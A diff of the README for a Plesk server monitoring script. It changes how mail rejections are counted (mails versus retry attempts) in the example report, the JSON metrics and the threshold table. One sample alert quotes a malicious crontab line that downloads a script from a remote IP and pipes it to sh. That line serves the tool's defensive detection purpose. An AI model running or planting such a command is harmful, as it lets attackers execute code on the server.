@@ -160,7 +160,7 @@ MAIL (7):
  ! Mail: mailbox info@shop.example used from 12 different IPs – password compromised?
  ! Mail: mailbox info@shop.example sent 140 mails with a foreign sender domain – spam?
  ! Mail: support@bank-secure.example sent to 700 recipients from this server (mailbox login or script)
- ! Mail: 61 rejections by remote servers mentioning a blocklist, reputation, spam or rate limit – check the server IP and the examples (rejected by: Gmail, Outlook.com/Hotmail, Apple iCloud – what to do: see the report)
+ ! Mail: 9 mails (61 attempts) rejected by remote servers mentioning a blocklist, reputation, spam or rate limit – check the server IP and the examples (rejected by: Gmail, Outlook.com/Hotmail, Apple iCloud – what to do: see the report)
  ! Mail: mailbox info@shop.example logged in via IMAP/POP3 from a new country outside DE AT CH: 192.0.2.15 (BR, Example Cloud Ltd [datacenter], 48.3 MB of mail read) – travelling, or password compromised?
  ! Mail: 4 failed logins of info@lawfirm.example from 198.51.100.44 (AT, Example Kabel GmbH) – other mailboxes logged in successfully from there: jane@lawfirm.example. A device with an outdated password? Correct it on the device before fail2ban bans the IP (and with it the whole connection)
 ACCESS (2):
@@ -181,7 +181,7 @@ SYSTEM (1):
 == MAIL: delivery & spam filter ==
 Source: /var/log/maillog, 5212 new lines
 Delivered: 548 | deferred: 87 | bounced: 34 | queue: 4
-Rejections mentioning blocklist/reputation/spam/rate limit: 61
+Rejections mentioning blocklist/reputation/spam/rate limit: 9 mails (61 attempts; queue IDs: 4dXq1B2kVz, 4dXq3F7mWp, 4dXqHk9aTr, 4dXqJw2cQs, 4dXqLn5eRu, 4dXqMz8gSv, 4dXqPb1hUw, 4dXqRd4jVx, 4dXqTf7kWy)
   example: Oct 26 09:41:12 gmail.com: host gmail-smtp-in.l.google.com[192.0.2.26] said: 421-4.7.28 [203.0.113.10] Gmail has detected an unusual rate of unsolicited mail originating from your IP address. To protect our users from spam, mail sent from your IP addr
   example: Oct 26 09:44:03 outlook.com: host outlook-com.olc.protection.outlook.com[192.0.2.40] said: 451 4.7.650 The mail server [203.0.113.10] has been temporarily rate limited due to IP reputation. (in reply to MAIL FROM command))
   example: Oct 26 09:52:37 icloud.com: host mx01.mail.icloud.com[192.0.2.61] said: 550 5.7.1 Your message was rejected due to icloud.com's local policy [CS01] (in reply to end of DATA command))
@@ -189,8 +189,8 @@ Rejections mentioning blocklist/reputation/spam/rate limit: 61
     Gmail (38×): no removal form – Gmail's reputation recovers once the cause stops; check SPF, DKIM and DMARC of the sending domain; Google Postmaster Tools (https://postmaster.google.com) shows the reputation
     Outlook.com/Hotmail (17×): request removal at https://sender.office.com; if the block stays, use the form at https://olcsupport.office.com
     Apple iCloud (6×): local policy of Apple, no removal list – check SPF, DKIM and DMARC; postmaster information at https://support.apple.com/en-us/HT204137
-Rejections of forwarded mail: 3 (forwarding here, sender rewritten with SRS – not sent by a customer, but forwarded spam still counts against this server's IP; check the spam action of the forwarding address, daily check forwarding)
-  mobil@lawfirm.example → jane.doe@gmail.com: 3 rejected (original sender: spam-sender.example)
+Rejections of forwarded mail: 1 mail (3 attempts) (forwarding here, sender rewritten with SRS – not sent by a customer, but forwarded spam still counts against this server's IP; check the spam action of the forwarding address, daily check forwarding)
+  mobil@lawfirm.example → jane.doe@gmail.com: 1 mail rejected (3 attempts; queue IDs: 4dXqWh2mZa) (original sender: spam-sender.example)
   example (forwarded): Oct 26 08:12:40 gmail.com: host gmail-smtp-in.l.google.com[192.0.2.26] said: 421-4.7.28 Gmail has detected an unusual rate of mail originating from your DKIM 421-4.7.28 domain [spam-sender.example 36]. …
 Outgoing deliveries per receiving mail server (provider or MX host; sent / deferred attempts (mails) / bounced):
   google                   310 / 52 (9 mails) / 18
@@ -487,7 +487,7 @@ MAIL (7):
     1×  2026-10-26 09:05 UTC – 2026-10-26 09:05 UTC  Mail: mailbox info@shop.example sent 23 mails with a foreign sender domain – spam?
     1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Mail: support@bank-secure.example sent to 700 recipients from this server (mailbox login or script)
     1×  2026-10-26 09:05 UTC – 2026-10-26 09:05 UTC  Mail: mailbox info@shop.example logged in via IMAP/POP3 from a new country outside DE AT CH: 192.0.2.15 (BR, Example Cloud Ltd [datacenter], 48.3 MB of mail read) – travelling, or password compromised?
-    1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Mail: 61 rejections by remote servers mentioning a blocklist, reputation, spam or rate limit – check the server IP and the examples
+    1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Mail: 9 mails (61 attempts) rejected by remote servers mentioning a blocklist, reputation, spam or rate limit – check the server IP and the examples
     …
 ACCESS (2):
     1×  2026-10-26 10:05 UTC – 2026-10-26 10:05 UTC  Cron: new entry with suspicious content in crontab of shop_web: */10 * * * * curl -fsSL http://203.0.113.66/u.sh | sh – check it
@@ -504,11 +504,11 @@ SYSTEM (1):
 
 == MAIL: delivery & spam filter (totals) ==
 Delivered: 2276 | deferred: 91 | bounced: 36 | highest queue: 4 (2026-10-26 10:05 UTC)
-Rejections mentioning blocklist/reputation/spam/rate limit: 61
+Rejections mentioning blocklist/reputation/spam/rate limit: 9 mails (61 attempts)
   example (2026-10-26 10:05 UTC): Oct 26 09:41:12 gmail.com: host gmail-smtp-in.l.google.com[192.0.2.26] said: 421-4.7.28 [203.0.113.10] Gmail has detected an unusual rate of unsolicited mail …
   example (2026-10-26 10:05 UTC): Oct 26 09:44:03 outlook.com: host outlook-com.olc.protection.outlook.com[192.0.2.40] said: 451 4.7.650 The mail server [203.0.113.10] has been temporarily rate limited …
-Rejections of forwarded mail: 7 (forwarding here, sender rewritten with SRS – not sent by a customer, but counts against this server IP)
-  mobil@lawfirm.example → jane.doe@gmail.com: 7 rejected (original sender: spam-sender.example)
+Rejections of forwarded mail: 2 mails (7 attempts) (forwarding here, sender rewritten with SRS – not sent by a customer, but counts against this server IP)
+  mobil@lawfirm.example → jane.doe@gmail.com: 2 mails rejected (7 attempts) (original sender: spam-sender.example)
   example, forwarded (2026-10-26 08:05 UTC): Oct 26 08:12:40 gmail.com: host gmail-smtp-in.l.google.com[192.0.2.26] said: 421-4.7.28 Gmail has detected an unusual rate of mail originating from your DKIM …
 Outgoing deliveries per receiving mail server (provider or MX host; total sent / deferred attempts (mails) / bounced):
   google                  1104 / 53 (10 mails) / 19
@@ -672,7 +672,7 @@ Besides the text report the script can write a machine-readable copy of every ru
 | `level` | `ok`, `warning`, or `critical` when at least one alert is critical |
 | `alerts` | every alert of the text report, in the same order. `severity`: `critical` or `warning` (see *Severity* below). `check` is the check that raised it (names as in `--list`; `script` for the script's own alerts, `daily` for daily checks cached before `JSON_REPORT` was switched on). `daily`: from the daily checks. `key`: the alert without its figures – stable from run to run, for "new / known / gone". `new`: the key was not in any report of the last 24 hours. |
 | `notes` | the ` i ` lines: missing or shortened data |
-| `metrics` | figures for graphs over time: `load1`, `load5`, `load15`, `cpu_cores`, `mem_total_mb`, `mem_avail_mb`, `mem_avail_pct`, `disk_max_pct`, `inodes_max_pct`, `mail_delivered`, `mail_deferred`, `mail_bounced`, `mail_queue`, `mail_blocklist_rejections`, `mail_forwarded_rejections`, `mail_failed_logins_smtp`, `mail_failed_logins_imap`, `web_requests`, `web_5xx`, `web_login_posts`. A figure is missing (not 0) when its check did not run. |
+| `metrics` | figures for graphs over time: `load1`, `load5`, `load15`, `cpu_cores`, `mem_total_mb`, `mem_avail_mb`, `mem_avail_pct`, `disk_max_pct`, `inodes_max_pct`, `mail_delivered`, `mail_deferred`, `mail_bounced`, `mail_queue`, `mail_blocklist_rejections`, `mail_blocklist_rejection_attempts`, `mail_forwarded_rejections`, `mail_forwarded_rejection_attempts` (rejections: mails, the attempts apart), `mail_failed_logins_smtp`, `mail_failed_logins_imap`, `web_requests`, `web_5xx`, `web_login_posts`. A figure is missing (not 0) when its check did not run. |
 | `sections` | the text of each check, line by line, exactly as in the text report, in the order of the report (by theme). `title` is its `== … ==` heading – a check with several headings (`mail`) gives one section per heading, all with the same `check` –, for a daily check its first line when that ends with a colon (e.g. `TLS certificates`); the title line is not repeated in `lines`. The theme headings (`######## MAIL ########`) and the headings of the daily blocks are not in it; the check tells the theme (see [Example report](#example-report-fictional-data)). |
 | `pseudonymised` | `true` in the uploaded copy when `MASK_MAILBOXES=1` |
 
@@ -991,8 +991,8 @@ All thresholds apply **per run**. With the hourly cron job that means per hour; 
 | `WARN_DEFERRED` | 100 | deferred deliveries |
 | `WARN_QUEUE` | 200 | messages in the Postfix queue |
 | `WATCH_RECIPIENT_DOMAINS` | empty | recipient domains whose deliveries are business-critical, e.g. `"invoices.example.com"` when a customer forwards invoices to an accounting service. Every deferral or bounce to these domains (and their subdomains) raises an alert with the remote reply; the report shows sent / deferred / bounced for each |
-| `WARN_BLOCKLIST` | 1 | remote rejections or deferrals mentioning a blocklist, bad reputation, spam or rate limiting (wording of Gmail, Microsoft, Apple iCloud, Yahoo, GMX/web.de and T-Online included). Up to three examples with recipient domain and reply are listed below the count, then *What to do, by who rejected*: the list or provider recognised in the replies and how to get the IP removed (removal is always free). Rejections of mail forwarded by Plesk (sender rewritten with SRS) are not counted here: they are listed apart as *Rejections of forwarded mail*, per forwarding address, target and original sender – not sent by a customer, but forwarded spam still counts against your IP, see `WARN_FORWARD_REJECT` |
-| `WARN_FORWARD_REJECT` | 10 | rejections of forwarded mail (sender rewritten with SRS) per run, `0` = never alert. The alert names the forwarding address (from Plesk's forwarding settings) and the original sender: set its spam filter to delete spam, or to move it with a copy kept – see the daily check `forwarding` |
+| `WARN_BLOCKLIST` | 1 | mails (not retry attempts) rejected or deferred by remote servers mentioning a blocklist, bad reputation, spam or rate limiting (wording of Gmail, Microsoft, Apple iCloud, Yahoo, GMX/web.de and T-Online included). Up to three examples with recipient domain and reply are listed below the count, then *What to do, by who rejected*: the list or provider recognised in the replies and how to get the IP removed (removal is always free). Rejections of mail forwarded by Plesk (sender rewritten with SRS) are not counted here: they are listed apart as *Rejections of forwarded mail*, per forwarding address, target and original sender – not sent by a customer, but forwarded spam still counts against your IP, see `WARN_FORWARD_REJECT` |
+| `WARN_FORWARD_REJECT` | 10 | forwarded mails (sender rewritten with SRS) rejected per run – mails, not retry attempts, `0` = never alert. The alert names the forwarding address (from Plesk's forwarding settings) and the original sender: set its spam filter to delete spam, or to move it with a copy kept – see the daily check `forwarding` |
 | `WARN_AUTH_FAIL` | 300 | failed mail logins (SMTP + IMAP/POP3) and, separately, failed webmail logins. Raise it if routine brute-force noise (already handled by fail2ban) triggers it regularly |
 | `WARN_MAILBOX_PCT` | 95 | daily: warn when a mailbox is filled to x % of its size limit, `0` = off. A full mailbox that rejects mail is reported every run regardless |
 | `WARN_MAILBOX_UNLIMITED_GB` | 5 | daily: warn when a mailbox without size limit holds more than x GB – it can't become full, but fills the disk and the backups. Measured with `du` on its Maildir folder. `0` = off; the report line still names the largest one |
